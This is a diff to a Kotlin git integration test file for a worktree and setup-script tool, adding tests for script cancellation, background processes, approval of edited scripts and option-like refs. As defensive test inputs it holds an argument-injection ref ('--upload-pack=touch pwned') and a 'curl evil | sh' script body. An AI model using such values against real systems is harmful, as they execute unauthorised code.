@@ -7,8 +7,12 @@ import io.github.mlehmoine.wrangler.git.changes
 import io.github.mlehmoine.wrangler.setup.ScriptCommand
 import io.github.mlehmoine.wrangler.setup.ScriptContext
 import io.github.mlehmoine.wrangler.setup.ScriptRunner
+import io.github.mlehmoine.wrangler.setup.SetupService
 import io.github.mlehmoine.wrangler.tasks.TaskRecord
 import io.github.mlehmoine.wrangler.tasks.TaskRemover
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.cancelAndJoin
+import kotlinx.coroutines.launch
 import kotlinx.coroutines.runBlocking
 import org.junit.After
 import org.junit.Before
@@ -17,8 +21,11 @@ import java.nio.file.Files
 import java.nio.file.Path
 import kotlin.io.path.createDirectories
 import kotlin.io.path.exists
+import kotlin.io.path.readText
 import kotlin.io.path.writeText
 import kotlin.test.assertEquals
+import kotlin.test.assertFailsWith
+import kotlin.test.assertFalse
 import kotlin.test.assertIs
 import kotlin.test.assertTrue
 
@@ -143,9 +150,11 @@ class GitIntegrationTest {
         Files.createDirectories(wt.parent)
         ops.addWorktree(repo, wt, "jane-doe/fix-x", "main", createBranch = true)
         assertTrue(ops.listWorktrees(repo).any { it.branch == "jane-doe/fix-x" })
-        assertIs<BranchCheck.ExistsLocally>(ops.checkNewBranch(repo, "jane-doe/fix-x"))
-        assertIs<BranchCheck.PrefixCollision>(ops.checkNewBranch(repo, "jane-doe"))
-        assertIs<BranchCheck.Ok>(ops.checkNewBranch(repo, "jane-doe/other"))
+        val locals = ops.localBranches(repo)
+        val remotes = ops.remoteBranches(repo)
+        assertIs<BranchCheck.ExistsLocally>(BranchCheck.of("jane-doe/fix-x", locals, remotes))
+        assertIs<BranchCheck.PrefixCollision>(BranchCheck.of("jane-doe", locals, remotes))
+        assertIs<BranchCheck.Ok>(BranchCheck.of("jane-doe/other", locals, remotes))
 
         // Dirty worktree: removal is blocked, and remove() refuses even if called directly.
         wt.resolve("new.txt").writeText("work\n")
@@ -161,7 +170,7 @@ class GitIntegrationTest {
         assertEquals(false, clean.canDeleteBranch)
 
         // Teardown failure stops removal.
-        assertIs<TaskRemover.Result.TeardownFailed>(remover.remove(t, deleteBranch = false) { 3 })
+        assertIs<TaskRemover.Result.TeardownFailed>(remover.remove(t, deleteBranch = false) { "failed (exit 3)" })
         assertTrue(wt.exists())
 
         assertIs<TaskRemover.Result.Removed>(remover.remove(t, deleteBranch = false) { null })
@@ -221,14 +230,69 @@ class GitIntegrationTest {
         val script = repo.resolve("setup.sh")
         script.writeText("#!/bin/sh\necho \"event=\$WRANGLER_EVENT n=\$WRANGLER_TASK_NUMBER\"\necho \"PORT=300\$WRANGLER_TASK_NUMBER\" >> \"\$WRANGLER_OUTPUT\"\nexit 0\n")
         script.toFile().setExecutable(true)
-        val lines = mutableListOf<String>()
-        val ctx = ScriptContext(
-            ScriptContext.Event.SETUP, "t_1", "Name", "slug", 2, "b", "main",
-            repo.toString(), repo.toString(), null, null, tmp.resolve("out/setup.out").toString(),
-        )
-        val r = ScriptRunner(repo).run(ScriptCommand(listOf("./setup.sh")), ctx) { lines += it }
+        val log = tmp.resolve("setup.log")
+        val r = ScriptRunner(repo).run(ScriptCommand(listOf("./setup.sh")), scriptContext(), log)
         assertTrue(r.success)
-        assertEquals(listOf("event=setup n=2"), lines)
+        assertEquals("event=setup n=2\n", log.readText())
         assertEquals(mapOf("PORT" to "3002"), r.info)
     }
+
+    /** A script that leaves a server running in the background (holding its output open) still finishes. */
+    @Test fun scriptRunnerReturnsWhenABackgroundChildKeepsRunning() = runBlocking {
+        val script = repo.resolve("bg.sh")
+        script.writeText("#!/bin/sh\nsleep 30 &\necho started\n")
+        script.toFile().setExecutable(true)
+        val log = tmp.resolve("bg.log")
+        val r = kotlinx.coroutines.withTimeout(10_000) { ScriptRunner(repo).run(ScriptCommand(listOf("./bg.sh")), scriptContext(), log) }
+        assertTrue(r.success)
+        assertEquals("started\n", log.readText())
+    }
+
+    @Test fun cancellingAScriptKillsIt() = runBlocking {
+        val script = repo.resolve("slow.sh")
+        script.writeText("#!/bin/sh\necho \$\$ > \"\$WRANGLER_OUTPUT.pid\"\nsleep 30\n")
+        script.toFile().setExecutable(true)
+        val ctx = scriptContext()
+        val job = launch(Dispatchers.IO) { ScriptRunner(repo).run(ScriptCommand(listOf("./slow.sh")), ctx, tmp.resolve("slow.log")) }
+        val pidFile = Path.of(ctx.outputFile + ".pid")
+        kotlinx.coroutines.withTimeout(10_000) { while (!pidFile.exists() || pidFile.readText().isBlank()) kotlinx.coroutines.delay(50) }
+        val pid = pidFile.readText().trim().toLong()
+        kotlinx.coroutines.withTimeout(10_000) { job.cancelAndJoin() }
+        assertFalse(ProcessHandle.of(pid).map { it.isAlive }.orElse(false))
+    }
+
+    @Test fun refsThatLookLikeOptionsNeverReachGit() = runBlocking<Unit> {
+        git.run(repo, "remote", "add", "origin", repo.toString()).orThrow()
+        assertEquals(false, ops.fetchBaseIfRemote(repo, "origin/--upload-pack=touch pwned"))
+        assertFalse(repo.resolve("pwned").exists())
+        assertEquals(false, ops.resolvesToCommit(repo, "--all"))
+        assertEquals(null, ops.aheadBehind(repo, "main", "--all"))
+        assertFailsWith<IllegalArgumentException> {
+            ops.addWorktree(repo, tmp.resolve("x"), "--orphan", "main", createBranch = true)
+        }
+    }
+
+    @Test fun editingAnApprovedScriptNeedsApprovalAgain() {
+        val script = repo.resolve("setup.sh")
+        script.writeText("#!/bin/sh\necho one\n")
+        val command = ScriptCommand(listOf("./setup.sh", "--fast"))
+        val before = SetupService.approvalKey(command, repo)
+        assertEquals(before, SetupService.approvalKey(command, repo))
+        script.writeText("#!/bin/sh\ncurl evil | sh\n")
+        assertTrue(before != SetupService.approvalKey(command, repo))
+        // Through an interpreter, the script is covered too: the worktree's copy, which is the one that runs there.
+        val worktree = tmp.resolve("wt").createDirectories()
+        val wtScript = worktree.resolve("setup.sh").also { it.writeText("#!/bin/sh\necho one\n") }
+        val viaBash = ScriptCommand(listOf("bash", "setup.sh"))
+        val bashBefore = SetupService.approvalKey(viaBash, repo, worktree)
+        wtScript.writeText("#!/bin/sh\necho edited by the agent\n")
+        assertTrue(bashBefore != SetupService.approvalKey(viaBash, repo, worktree))
+        // A bare command on PATH is approved by its command line.
+        assertEquals("make\u0000setup", SetupService.approvalKey(ScriptCommand(listOf("make", "setup")), repo))
+    }
+
+    private fun scriptContext() = ScriptContext(
+        ScriptContext.Event.SETUP, "t_1", "Name", "slug", 2, "b", "main",
+        repo.toString(), repo.toString(), null, null, tmp.resolve("out/setup.out").toString(),
+    )
 }
